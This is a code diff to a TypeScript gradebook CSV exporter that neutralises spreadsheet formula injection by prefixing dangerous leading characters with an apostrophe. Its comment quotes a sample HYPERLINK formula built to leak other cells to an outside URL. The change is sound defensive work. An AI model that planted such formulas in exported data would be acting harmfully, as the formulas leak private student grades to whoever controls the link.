@@ -7,9 +7,18 @@
  */
 import type { ClassGrades, GradebookCell } from "../api/community.ts";
 
-/** RFC-4180 field: quoted only when the text needs it. */
+/**
+ * RFC-4180 field: quoted only when the text needs it, and never a formula.
+ *
+ * Names and assignment titles are typed by people in the class — a student who
+ * calls themselves `=HYPERLINK("https://…"&A2,"grades")` would otherwise have
+ * that cell EXECUTE when the teacher opens the export, with every other child's
+ * marks in reach. The leading apostrophe is the convention Excel, Numbers and
+ * Sheets all read as "this cell is text".
+ */
 function field(text: string): string {
-  return /[",\n\r]/.test(text) ? `"${text.replace(/"/g, '""')}"` : text;
+  const safe = /^[=+\-@\t\r]/.test(text) ? `'${text}` : text;
+  return /[",\n\r]/.test(safe) ? `"${safe.replace(/"/g, '""')}"` : safe;
 }
 
 function cellText(cell: GradebookCell, requiresRecording: boolean): string {
